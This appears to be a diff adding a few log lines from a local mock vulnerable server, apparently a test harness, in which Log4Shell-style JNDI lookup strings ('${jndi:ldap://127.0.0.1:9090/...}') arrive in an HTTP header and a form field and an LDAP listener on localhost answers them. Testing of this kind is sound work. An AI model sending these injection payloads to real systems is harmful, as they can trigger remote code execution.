@@ -1,0 +1,5 @@
+[server] mock vulnerable app on http://127.0.0.1:8081
+[server] lookup triggered from header X-Api-Version: '${jndi:ldap://127.0.0.1:9090/t05-d8b3a4857e}'
+[server] LDAP bind reply b'0\x0c\x02\x01\x01a\x07\n\x01\x00\x04\x00\x04\x00' from 127.0.0.1:9090
+[server] lookup triggered from form q: '${jndi:ldap://127.0.0.1:9090/t05-ea111635e4}'
+[server] LDAP bind reply b'0\x0c\x02\x01\x01a\x07\n\x01\x00\x04\x00\x04\x00' from 127.0.0.1:9090
